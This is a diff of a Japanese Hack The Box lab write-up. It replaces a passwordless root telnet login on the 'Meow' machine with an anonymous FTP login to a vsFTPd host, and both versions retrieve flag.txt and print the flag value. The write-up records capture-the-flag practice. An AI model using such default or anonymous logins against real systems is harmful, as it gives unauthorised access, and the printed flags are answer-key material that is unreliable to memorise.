@@ -38,39 +38,31 @@ Nmap done: 1 IP address (1 host up) scanned in 19.72 seconds
 
 ```
 
-## Access
+## Acess
 
-IDはrootで入れた。flag.txtはホームディレクトリにあって、
-root権限なのでそのまま取れた。
+FTPにアクセスする。
+anonymousでログインできた。
 
 ```text
-Meow login: root
-Welcome to Ubuntu 20.04.2 LTS (GNU/Linux 5.4.0-77-generic x86_64)
-
- * Documentation:  https://help.ubuntu.com
- * Management:     https://landscape.canonical.com
- * Support:        https://ubuntu.com/advantage
-
-  System information as of Thu 11 Nov 2021 12:45:23 PM UTC
-
-  System load:  0.0               Processes:             139
-  Usage of /:   41.7% of 7.75GB   Users logged in:       0
-  Memory usage: 4%                IPv4 address for eth0: 10.129.185.217
-  Swap usage:   0%
-
-
-75 updates can be applied immediately.
-31 of these updates are standard security updates.
-To see these additional updates run: apt list --upgradable
-
-
-The list of available updates is more than a week old.
-To check for new updates run: sudo apt update
-
-Last login: Mon Sep  6 15:15:23 UTC 2021 from 10.10.14.18 on pts/0
-root@Meow:~# ls
-flag.txt  snap
-root@Meow:~# 
-root@Meow:~# cat flag.txt 
-b40abdfe23665f766f9c61ecba8a4c19
+┌─[htb-meruneru@htb-ykzqvvjuwj]─[~]
+└──╼ $ftp  10.129.69.179
+Connected to 10.129.69.179.
+220 (vsFTPd 3.0.3)
+Name (10.129.69.179:root): anonymous
+331 Please specify the password.
+Password:
+230 Login successful.
+Remote system type is UNIX.
+Using binary mode to transfer files.
+ftp> get flag.txt
+local: flag.txt remote: flag.txt
+200 PORT command successful. Consider using PASV.
+150 Opening BINARY mode data connection for flag.txt (32 bytes).
+226 Transfer complete.
+32 bytes received in 0.00 secs (24.4141 kB/s)
+ftp> exit
+221 Goodbye.
+┌─[htb-meruneru@htb-ykzqvvjuwj]─[~]
+└──╼ $cat flag.txt 
+035db21c881520061c53e0536e44f815
 ```
